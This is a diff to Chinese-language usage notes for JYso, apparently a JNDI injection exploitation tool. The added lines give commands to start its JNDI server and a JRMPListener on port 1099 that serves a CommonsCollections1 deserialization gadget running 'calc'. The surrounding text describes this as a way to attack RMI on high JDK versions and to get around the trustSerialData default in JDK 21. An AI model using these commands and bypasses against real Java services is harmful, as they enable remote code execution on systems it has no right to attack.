@@ -51,12 +51,21 @@ org.apache.tomcat.jdbc.pool.DataSourceFactory
 
 通过设置javaRemoteLocation来使用com.sun.jndi.ldap.Obj#decodeRmiObject还原Factory对象，从ldap转换成rmi进行绕过
 
-需要启动两次JYso，一次
+需要启动两次JYso
 
 ```
+java -jar JYso-[version].jar -j -i 127.0.0.1
 ```
+
+```
+java -cp JYso-[version].jar com.qi4l.jndi.exploit.JRMPListener 1099 -g CommonsCollections1 -p calc
+```
+
+即可高版本下rmi打gadgat
 
 # onlyref
+
+同上用于trustSerialData 绕过
 
 自 JDK 21 开始 com.sun.jndi.ldap.object.trustSerialData 参数默认为 false, 即无法通过 LDAP 协议触发反序列化
 
